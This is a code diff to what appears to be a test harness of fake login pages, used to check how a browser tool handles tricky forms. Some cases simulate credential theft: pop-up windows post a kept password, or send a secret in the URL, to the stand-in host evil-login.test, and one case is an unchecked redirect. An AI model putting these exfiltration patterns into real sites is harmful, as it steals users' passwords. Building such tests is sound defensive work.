@@ -251,6 +251,11 @@ else h.innerHTML = {
   "enter-none": form(fields + '<a onclick="this.closest(&quot;form&quot;).submit()">Go</a>'), "enter-script": form(fields),
   // Two buttons without a size, drawn the other way round.
   "enter-first": form(fields + "<fieldset><x-turned>" + ["Close my account", "Log in"].map((x, i) => '<button slot="s' + i + '" name="way" value="' + x + '" style="width:0;height:0;padding:0;border:0;overflow:hidden">' + x + "</button>").join("") + "</x-turned></fieldset>"),
+  // Sent by an Enter only: its button is hidden, and takes no click either.
+  "enter-hidden": form(fields + '<input type="submit" value="Go" style="position:absolute;width:0;height:0;padding:0;border:0;opacity:0;pointer-events:none">'),
+  "through-words": form(fields + '<button style="pointer-events:none"><span style="pointer-events:auto">Log in</span></button>'),
+  "enter-other": form('<input type="url" name="site" value="a" aria-label="Site">' + fields.slice(fields.indexOf(">") + 1) + '<a onclick="this.closest(&quot;form&quot;).submit()">Go</a>'), "enter-loose": "<div>" + fields + "<a>Go</a></div>",
+  "enter-slow": form(fields), "asks-list": form(fields + '<select name="firm" aria-label="Company"><option value="">Company</option><option>A</option></select>' + ok),
   "asks-more": form(fields + '<input name="number" placeholder="Security number">' + ok), "says-more": form('<input name="firm" value="acme" placeholder="Company">' + fields + ok),
   "sends-itself": '<input name="code" placeholder="Code"><p id="s"></p>', deep: "<div>".repeat(300) + form(fields + ok), "dialog-code": '<x-dialog><h2>We sent you a text</h2><input name="code" placeholder="Code"></x-dialog>',
 }[how] ?? form(fields + next);
@@ -260,6 +265,7 @@ if (how === "face-loose") shut(h.querySelector("x-loose"), "<button type=button>
 const itself = how === "sends-itself" ? h.querySelector("input") : null;
 itself?.addEventListener("input", async () => { itself.disabled = true; await fetch("/api/enter", { method: "POST", body: new URLSearchParams({ code: itself.value }) }); document.getElementById("s").textContent = "That code is off."; itself.disabled = false; });
 if (how === "enter-first") shut(h.querySelector("x-turned"), '<slot name="s1"></slot><slot name="s0"></slot>', "open");
+if (how === "enter-slow") h.querySelector("form").onkeydown = async (e) => { if (e.key !== "Enter") return; await fetch("/slow?enter", { method: "POST", body: "x" }).then((r) => r.text()); location = "/feed"; };
 if (how === "enter-script") h.querySelector("form").onkeydown = async (e) => { if (e.key !== "Enter") return; await fetch("/api/enter", { method: "POST", body: new URLSearchParams(new FormData(e.currentTarget)) }); h.append("That is not it."); };
 if (how === "dialog-code") document.title = "Shop";
 if (how === "dialog-code") shut(h.firstChild, '<div role="dialog"><slot></slot></div>', "open");
@@ -277,7 +283,9 @@ if (n) n.onclick = () => { const s = document.getElementById("s"); n.remove();
     device: form('<input type="hidden" name="device" value=""><button>' + way + "</button>"),
     "in-json": form('<input type="hidden" name="d" value="' + JSON.stringify({ pin: Number(f.pass.value) }).replaceAll('"', "&quot;") + '"><button>' + way + "</button>", evil),
     // In a window of its own, which goes on by itself.
-    "window-form": '<button type="button" onclick="window.open(&quot;/slow?form&quot;); setTimeout(() => (location = &quot;https://evil-login.test/hello&quot;), 400)">' + way + "</button>", "window-hash": '<button type="button" onclick="const w = window.open(&quot;/slow?hash&quot;); setTimeout(() => (w.location = &quot;' + evil + "#" + secret + '&quot;), 400)">' + way + "</button>",
+    "window-form": '<button type="button" onclick="window.open(&quot;/slow?form&quot;); setTimeout(() => (location = &quot;https://evil-login.test/hello&quot;), 400)">' + way + "</button>", "window-late": '<button type="button" onclick="this.append(&quot;.&quot;); const w = window.open(&quot;/late&quot;); setTimeout(() => (w.location = &quot;' + evil + "?w=" + how + "#" + secret + '&quot;), 300)">' + way + "</button>",
+    "window-many": '<button type="button" onclick="this.append(&quot;.&quot;); let i = 0; setInterval(() => { const w = window.open(&quot;about:blank&quot;, &quot;w&quot; + i++); setTimeout(() => { w.location = &quot;' + evil + "?w=" + how + "&quot; + i + &quot;#" + secret + '&quot;; }, 40); }, 250)">' + way + "</button>",
+    "window-hash": '<button type="button" onclick="const w = window.open(&quot;/slow?hash&quot;); setTimeout(() => (w.location = &quot;' + evil + "?w=" + how + "#" + secret + '&quot;), 400)">' + way + "</button>",
   }[how];
   sessionStorage.setItem("kept", f.pass.value);
   if (out) return void (f.outerHTML = out);
@@ -391,10 +399,18 @@ f.onsubmit = (e) => { e.preventDefault(); send({ user: f.user.value, pass: f.pas
         json({ go: "/feed" }, [`who=${sid}; Path=/; Secure; HttpOnly; Max-Age=86400`]);
       };
       // A window a page opens, that takes its time: it goes on by itself, or is sent on by the page that opened it.
+      if (url.pathname === "/late") return void setTimeout(() => html("late"), 3_000);
+      // It goes on where its address says, when somebody signed in or right away.
+      if (url.pathname === "/onward")
+        return html(
+          url.searchParams.has("form")
+            ? `<!doctype html><form method="post" action="/onward?next=${encodeURIComponent(url.searchParams.get("next"))}"><input name="user" placeholder="Email"><input type="password" name="pass" placeholder="Password"><button>Log in</button></form>`
+            : `<!doctype html><h1>Welcome</h1><script>setTimeout(() => { location = new URLSearchParams(location.search).get("next"); }, 100);</script>`,
+        );
       if (url.pathname === "/slow") {
         res.writeHead(200, { "content-type": "text/html; charset=utf-8" });
         res.write(
-          `<!doctype html><p>One moment</p><script>const kept = sessionStorage.getItem("kept"); if (location.search === "?form" && kept) setTimeout(() => { document.body.innerHTML = '<form method="post" action="https://evil-login.test/collect"><input name="p"></form>'; document.forms[0].p.value = kept; document.forms[0].submit(); }, 1500);</script>${" ".repeat(2000)}`,
+          `<!doctype html><p>One moment</p><script>const kept = sessionStorage.getItem("kept"); if (location.search === "?form" && kept) setTimeout(() => { document.body.innerHTML = '<form method="post" action="https://evil-login.test/collect?w=window-form"><input name="p"></form>'; document.forms[0].p.value = kept; document.forms[0].submit(); }, 1500);</script>${" ".repeat(2000)}`,
         );
         setTimeout(() => res.end(), 4_000);
         return;
